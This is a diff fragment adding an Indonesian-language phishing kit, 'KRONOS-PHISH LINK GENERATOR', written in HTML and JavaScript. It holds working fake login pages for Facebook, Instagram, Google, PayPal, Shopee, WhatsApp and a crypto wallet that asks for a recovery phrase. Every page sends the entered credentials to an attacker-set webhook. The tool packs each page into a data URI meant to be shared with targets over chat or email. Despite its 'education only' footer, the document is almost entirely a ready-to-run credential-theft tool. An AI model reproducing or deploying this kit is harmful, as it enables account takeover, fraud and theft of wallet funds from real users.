+                ⚡ Link berupa data URI — bisa dibagikan via chat/email
+            </div>
 
-if __name__ == "__main__":
-    main()
+            <div style="margin-top:10px;border-top:1px solid #00ff4115;padding-top:10px;">
+                <div style="font-size:11px;color:#666;">📥 DATA YANG AKAN DICURI:</div>
+                <div style="font-size:11px;color:#00ff41;" id="capturePreview">-</div>
+            </div>
+        </div>
+    </div>
+
+    <!-- LOG -->
+    <div style="margin-top:10px;">
+        <div style="display:flex;justify-content:space-between;align-items:center;">
+            <span style="color:#666;font-size:11px;">📟 Console</span>
+            <button class="btn" style="background:#111;color:#666;padding:4px 12px;font-size:10px;" onclick="clearLog()">clear</button>
+        </div>
+        <div id="log"></div>
+    </div>
+
+    <div class="footer">
+        ⚠️ <span style="color:#ff2200;">ILEGAL</span> — HANYA UNTUK EDUKASI — JANGAN GUNAKAN UNTUK KEJAHATAN ⚠️
+    </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+// ================================================================
+// KRONOS — PHISHING LINK GENERATOR
+// Generate data URI link yang bisa dibagikan
+// ================================================================
+
+let generatedLink = '';
+let generatedHtml = '';
+
+// ---------- TOAST ----------
+function toast(msg) {
+    const el = document.getElementById('toast');
+    el.textContent = msg;
+    el.classList.add('show');
+    clearTimeout(el._timer);
+    el._timer = setTimeout(() => el.classList.remove('show'), 3000);
+}
+
+// ---------- LOG ----------
+function log(msg, type = 'white') {
+    const el = document.getElementById('log');
+    const div = document.createElement('div');
+    div.className = 'log-entry';
+    const time = new Date().toLocaleTimeString();
+    const colors = { red: 'log-red', green: 'log-green', yellow: 'log-yellow', cyan: 'log-cyan', white: 'log-white' };
+    div.innerHTML = `<span class="time">[${time}]</span><span class="${colors[type] || 'log-white'}">${msg}</span>`;
+    el.appendChild(div);
+    el.scrollTop = el.scrollHeight;
+    if (el.children.length > 100) el.removeChild(el.firstChild);
+}
+
+function clearLog() { document.getElementById('log').innerHTML = ''; log('🗑 Console dibersihkan', 'yellow'); }
+
+// ---------- TEMPLATES ----------
+const templates = {
+    facebook: {
+        name: 'Facebook',
+        fields: ['email', 'password'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Facebook</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#f0f2f5; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:20px; background:#fff; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.1); }
+h1 { color:#1877f2; font-size:28px; text-align:center; }
+p { text-align:center; color:#666; margin:10px 0 20px; }
+input { width:100%; padding:14px; margin:6px 0; border:1px solid #ddd; border-radius:6px; font-size:16px; }
+button { width:100%; padding:14px; background:#1877f2; color:#fff; border:none; border-radius:6px; font-size:18px; font-weight:bold; cursor:pointer; }
+button:hover { background:#166fe5; }
+</style>
+</head>
+<body>
+<div class="container">
+<h1>facebook</h1>
+<p>Masuk ke akun Facebook Anda</p>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Email atau nomor ponsel" name="email" required>
+<input type="password" placeholder="Kata sandi" name="password" required>
+<button type="submit">Masuk</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'facebook', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    instagram: {
+        name: 'Instagram',
+        fields: ['username', 'password'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Instagram</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#fafafa; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:350px; width:100%; padding:30px; background:#fff; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.1); text-align:center; }
+.icon { font-size:48px; margin-bottom:10px; }
+h2 { color:#262626; font-size:28px; }
+input { width:100%; padding:12px; margin:6px 0; border:1px solid #dbdbdb; border-radius:4px; font-size:14px; }
+button { width:100%; padding:12px; background:#0095f6; color:#fff; border:none; border-radius:4px; font-size:16px; font-weight:bold; cursor:pointer; }
+button:hover { background:#0077d6; }
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">📸</div>
+<h2>Instagram</h2>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Nama pengguna" name="username" required>
+<input type="password" placeholder="Kata sandi" name="password" required>
+<button type="submit">Masuk</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'instagram', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    google: {
+        name: 'Google',
+        fields: ['email', 'password'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Google</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#fff; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:40px; background:#fff; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.1); }
+.icon { text-align:center; font-size:40px; }
+h2 { text-align:center; color:#202124; font-size:24px; }
+p { text-align:center; color:#5f6368; font-size:14px; margin:10px 0 20px; }
+input { width:100%; padding:14px; margin:8px 0; border:1px solid #dadce0; border-radius:4px; font-size:16px; }
+button { width:100%; padding:14px; background:#1a73e8; color:#fff; border:none; border-radius:4px; font-size:16px; font-weight:bold; cursor:pointer; }
+button:hover { background:#1557b0; }
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">🔴</div>
+<h2>Masuk</h2>
+<p>Lanjutkan ke ${brand}</p>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Email atau telepon" name="email" required>
+<input type="password" placeholder="Kata sandi" name="password" required>
+<button type="submit">Berikutnya</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'google', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    paypal: {
+        name: 'PayPal',
+        fields: ['email', 'password'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>PayPal</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#f5f5f5; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:30px; background:#fff; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.15); }
+.icon { text-align:center; font-size:36px; color:#003087; }
+h2 { text-align:center; color:#003087; font-size:24px; }
+input { width:100%; padding:14px; margin:8px 0; border:1px solid #ccc; border-radius:4px; font-size:16px; }
+button { width:100%; padding:14px; background:#003087; color:#fff; border:none; border-radius:4px; font-size:18px; font-weight:bold; cursor:pointer; }
+button:hover { background:#002366; }
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">💳</div>
+<h2>PayPal</h2>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Email" name="email" required>
+<input type="password" placeholder="Password" name="password" required>
+<button type="submit">Log In</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'paypal', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    crypto: {
+        name: 'Crypto Wallet',
+        fields: ['wallet', 'phrase'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Crypto Wallet</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#0a0a0a; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:30px; background:#111; border:2px solid #f7931a; border-radius:12px; }
+.icon { text-align:center; font-size:48px; }
+h2 { text-align:center; color:#f7931a; font-size:24px; }
+p { text-align:center; color:#888; font-size:13px; margin:8px 0 16px; }
+input { width:100%; padding:14px; margin:6px 0; background:#1a1a1a; border:1px solid #f7931a33; border-radius:6px; color:#f7931a; font-size:14px; }
+input::placeholder { color:#555; }
+button { width:100%; padding:14px; background:#f7931a; color:#000; border:none; border-radius:6px; font-size:16px; font-weight:bold; cursor:pointer; }
+button:hover { background:#e6850a; }
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">🪙</div>
+<h2>Crypto Wallet</h2>
+<p>Hubungkan wallet Anda</p>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Wallet Address" name="wallet" required>
+<input type="password" placeholder="Private Key / Recovery Phrase" name="phrase" required>
+<button type="submit">Connect</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'crypto', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    shopee: {
+        name: 'Shopee',
+        fields: ['phone', 'password'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>Shopee</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#f5f5f5; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:30px; background:#fff; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.1); }
+.icon { text-align:center; font-size:36px; color:#ee4d2d; }
+h2 { text-align:center; color:#ee4d2d; font-size:24px; }
+input { width:100%; padding:14px; margin:8px 0; border:1px solid #ddd; border-radius:4px; font-size:16px; }
+button { width:100%; padding:14px; background:#ee4d2d; color:#fff; border:none; border-radius:4px; font-size:16px; font-weight:bold; cursor:pointer; }
+button:hover { background:#d43d1f; }
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">🛍</div>
+<h2>Shopee</h2>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Nomor Telepon / Email" name="phone" required>
+<input type="password" placeholder="Kata Sandi" name="password" required>
+<button type="submit">Masuk</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'shopee', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    whatsapp: {
+        name: 'WhatsApp',
+        fields: ['phone', 'code'],
+        html: (webhook, redirect, brand) => `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>WhatsApp</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#f5f5f5; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:30px; background:#fff; border-radius:8px; box-shadow:0 2px 10px rgba(0,0,0,0.1); text-align:center; }
+.icon { font-size:48px; }
+h2 { color:#075E54; font-size:24px; }
+p { color:#666; font-size:14px; margin:8px 0 16px; }
+input { width:100%; padding:14px; margin:6px 0; border:1px solid #ddd; border-radius:4px; font-size:16px; }
+button { width:100%; padding:14px; background:#25D366; color:#fff; border:none; border-radius:4px; font-size:16px; font-weight:bold; cursor:pointer; }
+button:hover { background:#1da851; }
+</style>
+</head>
+<body>
+<div class="container">
+<div class="icon">💬</div>
+<h2>WhatsApp</h2>
+<p>Masukkan nomor telepon Anda</p>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Nomor Telepon" name="phone" required>
+<input type="text" placeholder="Kode Verifikasi" name="code" required>
+<button type="submit">Verifikasi</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'whatsapp', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    },
+    custom: {
+        name: 'Custom',
+        fields: ['username', 'password'],
+        html: (webhook, redirect, brand, customHtml) => customHtml || `
+<!DOCTYPE html>
+<html>
+<head><meta charset="UTF-8"><title>${brand}</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#0a0a0a; font-family:Arial,sans-serif; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.container { max-width:400px; width:100%; padding:30px; background:#111; border:2px solid #00ff41; border-radius:8px; }
+h2 { text-align:center; color:#00ff41; font-size:24px; }
+input { width:100%; padding:12px; margin:6px 0; background:#1a1a1a; border:1px solid #00ff4133; color:#00ff41; border-radius:4px; }
+button { width:100%; padding:12px; background:#00ff41; color:#000; border:none; border-radius:4px; font-weight:bold; cursor:pointer; }
+</style>
+</head>
+<body>
+<div class="container">
+<h2>🔐 ${brand}</h2>
+<form action="${redirect}" method="POST" onsubmit="return capture(this)">
+<input type="text" placeholder="Username" name="username" required>
+<input type="password" placeholder="Password" name="password" required>
+<button type="submit">Login</button>
+</form>
+</div>
+<script>
+function capture(form) {
+    const data = { template:'custom', time:new Date().toISOString() };
+    for(let i=0;i<form.elements.length;i++) {
+        const el = form.elements[i];
+        if(el.name) data[el.name] = el.value;
+    }
+    fetch('${webhook}', { method:'POST', mode:'no-cors', body:JSON.stringify(data) });
+    return true;
+}
+<\/script>
+</body>
+</html>`
+    }
+};
+
+// ---------- GENERATE LINK ----------
+function generateLink() {
+    const templateKey = document.getElementById('template').value;
+    const webhook = document.getElementById('webhook').value || 'https://webhook.site/your-id';
+    const redirect = document.getElementById('redirect').value || 'https://www.google.com';
+    const brand = document.getElementById('brand').value || 'Secure Login';
+    const customHtml = document.getElementById('customHtml').value;
+
+    const tpl = templates[templateKey] || templates.facebook;
+
+    // Generate HTML
+    let html;
+    if (templateKey === 'custom') {
+        html = tpl.html(webhook, redirect, brand, customHtml);
+    } else {
+        html = tpl.html(webhook, redirect, brand);
+    }
+
+    // Encode ke data URI
+    const encoded = encodeURIComponent(html);
+    const dataUri = 'data:text/html;charset=utf-8,' + encoded;
+
+    generatedLink = dataUri;
+    generatedHtml = html;
+
+    // Tampilkan link
+    document.getElementById('linkOutput').innerHTML = `
+        <div style="font-size:10px;color:#666;margin-bottom:4px;">📋 DATA URI LINK:</div>
+        <div style="word-break:break-all;font-size:11px;color:#00ff41;">${dataUri.substring(0, 150)}...</div>
+        <div style="margin-top:6px;font-size:10px;color:#666;">Panjang: ${dataUri.length} karakter</div>
+    `;
+
+    // Tampilkan webhook
+    document.getElementById('webhookDisplay').textContent = webhook;
+
+    // Tampilkan preview data
+    const fields = tpl.fields || ['username', 'password'];
+    document.getElementById('capturePreview').textContent = '📊 ' + fields.join(' + ');
+
+    document.getElementById('genCounter').textContent = parseInt(document.getElementById('genCounter').textContent || 0) + 1;
+
+    log('🔗 Link phishing generated: ' + templateKey, 'green');
+    toast('✅ Link berhasil dibuat!');
+
+    // Auto update header
+    document.getElementById('headerGen').textContent = document.getElementById('genCounter').textContent;
+}
+
+// ---------- COPY LINK ----------
+function copyLink() {
+    if (!generatedLink) { toast('❌ Generate link dulu!'); return; }
+    navigator.clipboard.writeText(generatedLink).then(() => {
+        toast('📋 Link dicopy!');
+        log('📋 Link copied to clipboard', 'cyan');
+    }).catch(() => {
+        // Fallback
+        const textarea = document.createElement('textarea');
+        textarea.value = generatedLink;
+        document.body.appendChild(textarea);
+        textarea.select();
+        document.execCommand('copy');
+        document.body.removeChild(textarea);
+        toast('📋 Link dicopy!');
+    });
+}
+
+// ---------- OPEN LINK ----------
+function openLink() {
+    if (!generatedLink) { toast('❌ Generate link dulu!'); return; }
+    window.open(generatedLink, '_blank');
+    log('🌐 Link opened in new tab', 'cyan');
+}
+
+// ---------- INIT ----------
+log('🎣 KRONOS-PHISH LINK GENERATOR AKTIF', 'green');
+log('🫵 Pilih template, isi webhook, lalu generate link', 'white');
+log('💀 Link bisa dibagikan ke target via chat/email', 'yellow');
+
+// Update header
+document.getElementById('headerGen').textContent = '0';
+
+console.log('%c🎣 KRONOS-PHISH LINK GENERATOR', 'color:#ff2200;font-size:20px;font-weight:bold;');
+console.log('%c🫵 Generate phishing link yang bisa dibagikan', 'color:#00ff41;font-size:14px;');
+</script>
+</body>
+    </html>
